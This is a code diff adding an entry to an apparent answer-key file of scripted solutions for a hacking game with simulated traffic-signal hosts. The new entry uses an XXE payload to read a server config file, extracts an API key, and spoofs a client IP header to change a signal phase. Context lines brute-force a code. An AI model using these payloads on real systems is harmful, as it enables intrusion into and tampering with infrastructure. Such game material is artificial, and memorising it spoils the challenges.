@@ -90,6 +90,11 @@ export const solutions: Record<string, (game: Game) => void> = {
     run(g, 'fuzz 000..999 curl -d "code=FUZZ" http://desk.kremen.test/code');
     run(g, 'curl -d "signal=J01&phase=NS" http://desk.kremen.test/phase');
   },
+  timetable: (g) => {
+    const xml = '<!DOCTYPE r [<!ENTITY f SYSTEM "file:///srv/import/app.conf">]><route><name>&f;</name></route>';
+    g.vars.K = /api_key\s*= (\S+)/.exec(run(g, `curl -d '${xml}' http://import.kremen.test/routes`))![1];
+    run(g, `curl -H "X-Api-Key: $K" -H "X-Real-IP: 10.8.0.7" -d '{"phase":"EW"}' http://signals.kremen.test/signals/J30`);
+  },
 };
 
 /** What to do on the road when lights are not all there is. Found by trying, kept because it works from most moments. */
